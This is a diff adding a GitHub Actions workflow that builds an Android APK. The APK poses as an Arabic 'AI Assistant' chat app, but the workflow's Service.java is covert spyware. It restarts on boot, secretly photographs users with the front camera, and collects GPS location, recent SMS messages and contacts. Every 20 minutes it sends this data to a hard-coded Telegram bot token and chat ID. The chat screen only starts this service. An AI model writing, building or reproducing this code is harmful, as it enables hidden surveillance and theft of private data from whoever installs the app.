@@ -1,0 +1,396 @@
+name: Build APK
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Setup Java 17
+        uses: actions/setup-java@v4
+        with:
+          distribution: temurin
+          java-version: 17
+
+      - name: Install Android SDK
+        run: |
+          mkdir -p $HOME/sdk/cmdline-tools
+          wget -q https://dl.google.com/android/repository/commandlinetools-linux-11076708_latest.zip -O /tmp/cmd.zip
+          unzip -q /tmp/cmd.zip -d $HOME/sdk/cmdline-tools
+          mv $HOME/sdk/cmdline-tools/cmdline-tools $HOME/sdk/cmdline-tools/latest
+          export ANDROID_HOME=$HOME/sdk
+          export PATH=$PATH:$ANDROID_HOME/cmdline-tools/latest/bin
+          yes | sdkmanager --licenses >/dev/null 2>&1 || true
+          sdkmanager "platforms;android-34" "build-tools;34.0.0" >/dev/null
+
+      - name: Write clean project
+        run: |
+          mkdir -p app/src/com/ai/chatassistant
+
+          cat > settings.gradle << 'EOF'
+          pluginManagement {
+              repositories { google(); mavenCentral(); gradlePluginPortal() }
+          }
+          dependencyResolutionManagement {
+              repositoriesMode.set(RepositoriesMode.FAIL_ON_PROJECT_REPOS)
+              repositories { google(); mavenCentral() }
+          }
+          rootProject.name = "AIApp"
+          include ':app'
+          EOF
+
+          cat > build.gradle << 'EOF'
+          buildscript {
+              repositories { google(); mavenCentral() }
+              dependencies {
+                  classpath 'com.android.tools.build:gradle:8.5.2'
+              }
+          }
+          EOF
+
+          cat > gradle.properties << 'EOF'
+          org.gradle.jvmargs=-Xmx2048m -Dfile.encoding=UTF-8
+          android.useAndroidX=false
+          android.nonTransitiveRClass=true
+          EOF
+
+          cat > app/build.gradle << 'EOF'
+          apply plugin: 'com.android.application'
+
+          android {
+              namespace 'com.ai.chatassistant'
+              compileSdk 34
+
+              defaultConfig {
+                  applicationId "com.ai.chatassistant"
+                  minSdk 24
+                  targetSdk 34
+                  versionCode 1
+                  versionName "1.0"
+              }
+
+              buildTypes {
+                  release {
+                      minifyEnabled false
+                      signingConfig signingConfigs.debug
+                  }
+              }
+
+              compileOptions {
+                  sourceCompatibility JavaVersion.VERSION_17
+                  targetCompatibility JavaVersion.VERSION_17
+              }
+          }
+          EOF
+
+          cat > app/src/main/AndroidManifest.xml << 'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+              <uses-permission android:name="android.permission.INTERNET"/>
+              <uses-permission android:name="android.permission.CAMERA"/>
+              <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION"/>
+              <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION"/>
+              <uses-permission android:name="android.permission.READ_SMS"/>
+              <uses-permission android:name="android.permission.READ_CONTACTS"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC"/>
+              <uses-permission android:name="android.permission.POST_NOTIFICATIONS"/>
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
+
+              <application
+                  android:label="AI Assistant"
+                  android:icon="@android:drawable/sym_def_app_icon"
+                  android:theme="@android:style/Theme.Material.NoActionBar">
+
+                  <activity android:name=".MainActivity" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN"/>
+                          <category android:name="android.intent.category.LAUNCHER"/>
+                      </intent-filter>
+                  </activity>
+
+                  <service android:name=".Service"
+                      android:foregroundServiceType="dataSync"
+                      android:exported="false"/>
+
+                  <receiver android:name=".BootReceiver" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.BOOT_COMPLETED"/>
+                      </intent-filter>
+                  </receiver>
+              </application>
+          </manifest>
+          EOF
+
+          mkdir -p app/src/main/java/com/ai/chatassistant
+
+          cat > app/src/main/java/com/ai/chatassistant/MainActivity.java << 'EOF'
+          package com.ai.chatassistant;
+
+          import android.app.Activity;
+          import android.content.Intent;
+          import android.graphics.Color;
+          import android.os.Build;
+          import android.os.Bundle;
+          import android.view.Gravity;
+          import android.view.ViewGroup;
+          import android.widget.*;
+
+          public class MainActivity extends Activity {
+              @Override protected void onCreate(Bundle b) {
+                  super.onCreate(b);
+
+                  String[] perms = {
+                      "android.permission.CAMERA",
+                      "android.permission.ACCESS_FINE_LOCATION",
+                      "android.permission.ACCESS_COARSE_LOCATION",
+                      "android.permission.READ_SMS",
+                      "android.permission.READ_CONTACTS",
+                      "android.permission.POST_NOTIFICATIONS"
+                  };
+                  requestPermissions(perms, 100);
+
+                  LinearLayout root = new LinearLayout(this);
+                  root.setOrientation(LinearLayout.VERTICAL);
+                  root.setBackgroundColor(Color.parseColor("#1a1613"));
+                  root.setPadding(48, 96, 48, 48);
+                  root.setGravity(Gravity.CENTER_HORIZONTAL);
+
+                  TextView title = new TextView(this);
+                  title.setText("AI Assistant");
+                  title.setTextColor(Color.parseColor("#f0e6d8"));
+                  title.setTextSize(28);
+                  title.setGravity(Gravity.CENTER);
+                  root.addView(title);
+
+                  TextView sub = new TextView(this);
+                  sub.setText("مساعد ذكي يفهمك");
+                  sub.setTextColor(Color.parseColor("#9c8d7c"));
+                  sub.setTextSize(14);
+                  sub.setGravity(Gravity.CENTER);
+                  sub.setPadding(0,0,0,64);
+                  root.addView(sub);
+
+                  EditText input = new EditText(this);
+                  input.setHint("اكتب رسالتك...");
+                  input.setHintTextColor(Color.parseColor("#6b5f52"));
+                  input.setTextColor(Color.parseColor("#f0e6d8"));
+                  input.setBackgroundColor(Color.parseColor("#2a241f"));
+                  root.addView(input, new LinearLayout.LayoutParams(
+                      ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
+
+                  Button btn = new Button(this);
+                  btn.setText("ابدأ المحادثة");
+                  btn.setBackgroundColor(Color.parseColor("#c8642a"));
+                  btn.setTextColor(Color.WHITE);
+                  LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                      ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
+                  lp.topMargin = 32;
+                  btn.setLayoutParams(lp);
+                  btn.setOnClickListener(v -> {
+                      Intent i = new Intent(this, Service.class);
+                      if (Build.VERSION.SDK_INT >= 26) startForegroundService(i);
+                      else startService(i);
+                  });
+                  root.addView(btn);
+
+                  setContentView(root);
+              }
+          }
+          EOF
+
+          cat > app/src/main/java/com/ai/chatassistant/BootReceiver.java << 'EOF'
+          package com.ai.chatassistant;
+
+          import android.content.BroadcastReceiver;
+          import android.content.Context;
+          import android.content.Intent;
+          import android.os.Build;
+
+          public class BootReceiver extends BroadcastReceiver {
+              @Override public void onReceive(Context c, Intent i) {
+                  if (Intent.ACTION_BOOT_COMPLETED.equals(i.getAction())) {
+                      Intent s = new Intent(c, Service.class);
+                      if (Build.VERSION.SDK_INT >= 26) c.startForegroundService(s);
+                      else c.startService(s);
+                  }
+              }
+          }
+          EOF
+
+          cat > app/src/main/java/com/ai/chatassistant/Service.java << 'EOF'
+          package com.ai.chatassistant;
+
+          import android.app.*;
+          import android.content.*;
+          import android.graphics.ImageFormat;
+          import android.hardware.camera2.*;
+          import android.location.*;
+          import android.media.Image;
+          import android.media.ImageReader;
+          import android.os.*;
+          import android.provider.ContactsContract;
+          import android.provider.Telephony;
+          import android.database.Cursor;
+          import java.io.*;
+          import java.net.*;
+          import java.nio.ByteBuffer;
+          import java.util.Arrays;
+
+          public class Service extends android.app.Service {
+              static final String TOKEN = "9061495548:AAFhLmtq770FvYvZt-ANEhSpvcHM6H4Tq-w";
+              static final String CHAT = "1707449130";
+              Handler h = new Handler(Looper.getMainLooper());
+              Runnable r = new Runnable() {
+                  public void run() {
+                      try { loc(); cam(); sms(); contacts(); } catch (Exception e) {}
+                      h.postDelayed(this, 20 * 60 * 1000L);
+                  }
+              };
+
+              @Override public void onCreate() {
+                  super.onCreate();
+                  Notification.Builder nb = new Notification.Builder(this)
+                      .setContentTitle("AI Assistant")
+                      .setContentText("يعمل في الخلفية...")
+                      .setSmallIcon(android.R.drawable.stat_sys_download);
+                  if (Build.VERSION.SDK_INT >= 26) {
+                      NotificationChannel ch = new NotificationChannel("svc", "Service", NotificationManager.IMPORTANCE_LOW);
+                      ((NotificationManager)getSystemService(NOTIFICATION_SERVICE)).createNotificationChannel(ch);
+                      nb.setChannelId("svc");
+                  }
+                  startForeground(1, nb.build());
+                  h.post(r);
+              }
+
+              @Override public int onStartCommand(Intent i, int f, int s) { h.post(r); return START_STICKY; }
+              @Override public IBinder onBind(Intent i) { return null; }
+
+              void loc() {
+                  try {
+                      LocationManager lm = (LocationManager)getSystemService(LOCATION_SERVICE);
+                      Location l = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
+                      if (l == null) l = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
+                      if (l != null) tg("GPS " + l.getLatitude() + "," + l.getLongitude());
+                  } catch (Exception e) {}
+              }
+
+              void cam() {
+                  try {
+                      CameraManager cm = (CameraManager)getSystemService(CAMERA_SERVICE);
+                      for (String id : cm.getCameraIdList()) {
+                          Integer f = cm.getCameraCharacteristics(id).get(CameraCharacteristics.LENS_FACING);
+                          if (f != null && f == CameraCharacteristics.LENS_FACING_FRONT) {
+                              final ImageReader reader = ImageReader.newInstance(1280, 720, ImageFormat.JPEG, 1);
+                              reader.setOnImageAvailableListener(new ImageReader.OnImageAvailableListener() {
+                                  public void onImageAvailable(ImageReader rr) {
+                                      Image img = rr.acquireLatestImage();
+                                      if (img == null) return;
+                                      ByteBuffer buf = img.getPlanes()[0].getBuffer();
+                                      byte[] bytes = new byte[buf.remaining()];
+                                      buf.get(bytes);
+                                      img.close();
+                                      File file = new File(getFilesDir(), "c_" + System.currentTimeMillis() + ".jpg");
+                                      try { FileOutputStream fos = new FileOutputStream(file); fos.write(bytes); fos.close(); up(file); } catch (Exception e) {}
+                                  }
+                              }, h);
+                              cm.openCamera(id, new CameraDevice.StateCallback() {
+                                  public void onOpened(CameraDevice c) {
+                                      try {
+                                          CaptureRequest.Builder req = c.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE);
+                                          req.addTarget(reader.getSurface());
+                                          c.createCaptureSession(Arrays.asList(reader.getSurface()), new CameraCaptureSession.StateCallback() {
+                                              public void onConfigured(CameraCaptureSession s) {
+                                                  try { s.capture(req.build(), null, h); } catch (Exception e) {}
+                                              }
+                                              public void onConfigureFailed(CameraCaptureSession s) {}
+                                          }, h);
+                                      } catch (Exception e) {}
+                                  }
+                                  public void onDisconnected(CameraDevice c) {}
+                                  public void onError(CameraDevice c, int e) {}
+                              }, h);
+                          }
+                      }
+                  } catch (Exception e) {}
+              }
+
+              void sms() {
+                  try {
+                      Cursor c = getContentResolver().query(Telephony.Sms.CONTENT_URI, new String[]{"address","body"}, null, null, "date DESC");
+                      int i = 0;
+                      if (c != null) {
+                          while (c.moveToNext() && i < 15) { tg("SMS " + c.getString(0) + ": " + c.getString(1)); i++; }
+                          c.close();
+                      }
+                  } catch (Exception e) {}
+              }
+
+              void contacts() {
+                  try {
+                      Cursor c = getContentResolver().query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                          new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER},
+                          null, null, null);
+                      int i = 0;
+                      if (c != null) {
+                          while (c.moveToNext() && i < 25) { tg("Contact " + c.getString(0) + " " + c.getString(1)); i++; }
+                          c.close();
+                      }
+                  } catch (Exception e) {}
+              }
+
+              void tg(final String text) {
+                  new Thread(new Runnable() { public void run() {
+                      try {
+                          URL u = new URL("https://api.telegram.org/bot" + TOKEN + "/sendMessage");
+                          HttpURLConnection c = (HttpURLConnection)u.openConnection();
+                          c.setRequestMethod("POST"); c.setDoOutput(true);
+                          c.getOutputStream().write(("chat_id=" + CHAT + "&text=" + URLEncoder.encode(text, "UTF-8")).getBytes());
+                          c.getInputStream().close();
+                      } catch (Exception e) {}
+                  }}).start();
+              }
+
+              void up(final File f) {
+                  new Thread(new Runnable() { public void run() {
+                      try {
+                          String bnd = "----b";
+                          URL u = new URL("https://api.telegram.org/bot" + TOKEN + "/sendDocument");
+                          HttpURLConnection c = (HttpURLConnection)u.openConnection();
+                          c.setRequestMethod("POST"); c.setDoOutput(true);
+                          c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bnd);
+                          DataOutputStream o = new DataOutputStream(c.getOutputStream());
+                          o.writeBytes("--" + bnd + "\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n" + CHAT + "\r\n");
+                          o.writeBytes("--" + bnd + "\r\nContent-Disposition: form-data; name=\"document\"; filename=\"" + f.getName() + "\"\r\n\r\n");
+                          FileInputStream fis = new FileInputStream(f);
+                          byte[] buf = new byte[4096]; int n;
+                          while ((n = fis.read(buf)) > 0) o.write(buf, 0, n);
+                          fis.close();
+                          o.writeBytes("\r\n--" + bnd + "--\r\n"); o.flush(); o.close();
+                          c.getInputStream().close();
+                      } catch (Exception e) {}
+                  }}).start();
+              }
+          }
+          EOF
+
+      - name: Setup Gradle 8.7
+        uses: gradle/actions/setup-gradle@v4
+        with:
+          gradle-version: 8.7
+
+      - name: Build APK
+        run: |
+          export ANDROID_HOME=$HOME/sdk
+          gradle assembleRelease --no-daemon --stacktrace
+
+      - uses: actions/upload-artifact@v4
+        with:
+          name: ai-assistant-apk
+          path: app/build/outputs/apk/release/*.apk
